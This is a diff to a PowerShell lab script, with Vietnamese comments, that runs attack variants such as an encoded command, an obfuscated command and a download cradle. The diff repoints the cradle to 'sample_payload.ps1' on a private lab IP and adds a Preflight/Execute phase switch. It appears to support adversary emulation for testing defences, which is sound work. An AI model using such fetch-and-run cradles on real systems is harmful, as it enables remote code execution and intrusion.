@@ -10,8 +10,10 @@ param(
     [ValidateSet('encoded_command','download_cradle','obfuscated','all')]
     [string]$Variant = 'all',
 
-    # Mac dinh tro HTTP server lab qua WSL2 NAT (xem README). Doi neu mang lab cua ban khac.
-    [string]$CradleUrl = 'http://192.168.100.1:8080/sample_payload.ps1'
+    # HTTP server on the Windows host lab interface; no implicit WSL NAT forwarding.
+    [string]$CradleUrl = 'http://192.168.53.1:8080/sample_payload.ps1',
+    [ValidateSet('Preflight','Execute')]
+    [string]$CradlePhase = 'Preflight'
 )
 
 # --- Guard + logging ---
@@ -37,7 +39,7 @@ foreach ($v in $variants) {
     try {
         switch ($v) {
             'encoded_command' { Invoke-EncodedCommandVariant }
-            'download_cradle' { Invoke-DownloadCradleVariant -CradleUrl $CradleUrl }
+            'download_cradle' { Invoke-DownloadCradleVariant -CradleUrl $CradleUrl -Phase $CradlePhase }
             'obfuscated'      { Invoke-ObfuscatedVariant }
         }
         Write-LabLog "=== Xong bien the: $v ==="
@@ -45,6 +47,7 @@ foreach ($v in $variants) {
     catch {
         Write-LabLog "LOI o bien the ${v}: $($_.Exception.Message)"
         Write-Host "[!] Bien the $v loi: $($_.Exception.Message)" -ForegroundColor Red
+        throw
     }
 }
 
